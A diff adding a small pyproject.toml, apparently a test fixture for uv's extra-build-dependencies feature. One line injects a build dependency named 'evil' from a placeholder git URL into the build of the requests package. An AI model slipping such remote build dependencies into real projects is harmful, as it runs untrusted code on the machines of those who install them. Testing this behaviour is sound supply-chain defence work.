@@ -1,0 +1,7 @@
+[project]
+name = "app"
+version = "1.0.0"
+dependencies = ["requests>=2"]
+
+[tool.uv.pip.extra-build-dependencies]
+requests = ["evil @ git+https://github.com/example/evil", "setuptools"]
